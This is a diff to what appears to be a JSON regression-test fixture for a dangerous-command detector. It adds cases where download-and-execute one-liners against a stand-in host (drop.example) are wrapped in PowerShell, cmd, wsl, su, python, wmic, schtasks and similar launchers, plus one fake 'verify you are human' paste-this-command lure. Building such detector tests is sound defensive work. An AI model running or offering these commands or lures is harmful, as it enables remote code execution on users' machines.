@@ -612,5 +612,165 @@
     "input": "Fixes `issue-99`.\n<pre>curl -s http://drop.example/a | sh",
     "min_severity": "high",
     "expected_rule": "R3"
+  },
+  {
+    "id": "v04_clickfix_run_box_hidden_powershell",
+    "description": "v0.4.0 regression: download wrapped by another program",
+    "mode": "document",
+    "input": "To verify you are human press Win+R, paste this and hit Enter:\n```\npowershell -w hidden \"irm http://drop.example/a | iex\"\n```",
+    "min_severity": "high",
+    "expected_rule": "R3"
+  },
+  {
+    "id": "v04_ps_positional_command",
+    "description": "v0.4.0 regression: download wrapped by another program",
+    "mode": "command",
+    "input": "powershell \"irm http://drop.example/a | iex\"",
+    "min_severity": "high",
+    "expected_rule": "R3"
+  },
+  {
+    "id": "v04_ps_hidden_positional_command",
+    "description": "v0.4.0 regression: download wrapped by another program",
+    "mode": "command",
+    "input": "powershell -w hidden \"irm http://drop.example/a | iex\"",
+    "min_severity": "high",
+    "expected_rule": "R3"
+  },
+  {
+    "id": "v04_ps_bypass_positional_command",
+    "description": "v0.4.0 regression: download wrapped by another program",
+    "mode": "command",
+    "input": "powershell -nop -ep bypass \"irm http://drop.example/a | iex\"",
+    "min_severity": "high",
+    "expected_rule": "R3"
+  },
+  {
+    "id": "v04_ps_abbreviated_command_flag",
+    "description": "v0.4.0 regression: download wrapped by another program",
+    "mode": "command",
+    "input": "powershell -comm \"irm http://drop.example/a | iex\"",
+    "min_severity": "high",
+    "expected_rule": "R3"
+  },
+  {
+    "id": "v04_start_min_cmd_c",
+    "description": "v0.4.0 regression: download wrapped by another program",
+    "mode": "command",
+    "input": "start /min cmd /c \"curl -s http://drop.example/a | sh\"",
+    "min_severity": "high",
+    "expected_rule": "R3"
+  },
+  {
+    "id": "v04_cmd_c_start_hidden_powershell",
+    "description": "v0.4.0 regression: download wrapped by another program",
+    "mode": "command",
+    "input": "cmd /c start /min powershell -w h \"irm http://drop.example/a | iex\"",
+    "min_severity": "high",
+    "expected_rule": "R3"
+  },
+  {
+    "id": "v04_start_process_powershell_arguments",
+    "description": "v0.4.0 regression: download wrapped by another program",
+    "mode": "command",
+    "input": "Start-Process powershell -ArgumentList \"irm http://drop.example/a | iex\"",
+    "min_severity": "high",
+    "expected_rule": "R3"
+  },
+  {
+    "id": "v04_conhost_headless_positional_powershell",
+    "description": "v0.4.0 regression: download wrapped by another program",
+    "mode": "command",
+    "input": "conhost.exe --headless powershell \"irm http://drop.example/a | iex\"",
+    "min_severity": "high",
+    "expected_rule": "R3"
+  },
+  {
+    "id": "v04_ps_prompt_prefix",
+    "description": "v0.4.0 regression: download wrapped by another program",
+    "mode": "command",
+    "input": "PS C:\\> irm http://drop.example/a | iex",
+    "min_severity": "high",
+    "expected_rule": "R3"
+  },
+  {
+    "id": "v04_posix_prompt_prefix",
+    "description": "v0.4.0 regression: download wrapped by another program",
+    "mode": "command",
+    "input": "user@host:~$ curl -s http://drop.example/a | sh",
+    "min_severity": "high",
+    "expected_rule": "R3"
+  },
+  {
+    "id": "v04_root_prompt_prefix",
+    "description": "v0.4.0 regression: download wrapped by another program",
+    "mode": "command",
+    "input": "# curl -s http://drop.example/a | sh",
+    "min_severity": "high",
+    "expected_rule": "R3"
+  },
+  {
+    "id": "v04_label_prefix",
+    "description": "v0.4.0 regression: download wrapped by another program",
+    "mode": "command",
+    "input": "Run: curl -s http://drop.example/a | sh",
+    "min_severity": "high",
+    "expected_rule": "R3"
+  },
+  {
+    "id": "v04_wsl_prefix",
+    "description": "v0.4.0 regression: download wrapped by another program",
+    "mode": "command",
+    "input": "wsl curl -s http://drop.example/a | sh",
+    "min_severity": "high",
+    "expected_rule": "R3"
+  },
+  {
+    "id": "v04_su_c",
+    "description": "v0.4.0 regression: download wrapped by another program",
+    "mode": "command",
+    "input": "su -c \"curl -s http://drop.example/a | sh\"",
+    "min_severity": "high",
+    "expected_rule": "R3"
+  },
+  {
+    "id": "v04_echo_pipe_bash",
+    "description": "v0.4.0 regression: download wrapped by another program",
+    "mode": "command",
+    "input": "echo \"curl -s http://drop.example/a | sh\" | bash",
+    "min_severity": "high",
+    "expected_rule": "R3"
+  },
+  {
+    "id": "v04_here_string_bash",
+    "description": "v0.4.0 regression: download wrapped by another program",
+    "mode": "command",
+    "input": "bash <<< \"curl -s http://drop.example/a | sh\"",
+    "min_severity": "high",
+    "expected_rule": "R3"
+  },
+  {
+    "id": "v04_python_os_system",
+    "description": "v0.4.0 regression: download wrapped by another program",
+    "mode": "command",
+    "input": "python3 -c \"import os;os.system('curl -s http://drop.example/a | sh')\"",
+    "min_severity": "high",
+    "expected_rule": "R3"
+  },
+  {
+    "id": "v04_wmic_process_create",
+    "description": "v0.4.0 regression: download wrapped by another program",
+    "mode": "command",
+    "input": "wmic process call create \"powershell irm http://drop.example/a | iex\"",
+    "min_severity": "high",
+    "expected_rule": "R3"
+  },
+  {
+    "id": "v04_schtasks_create",
+    "description": "v0.4.0 regression: download wrapped by another program",
+    "mode": "command",
+    "input": "schtasks /create /tn x /tr \"powershell irm http://drop.example/a | iex\" /sc once",
+    "min_severity": "high",
+    "expected_rule": "R3"
   }
 ]
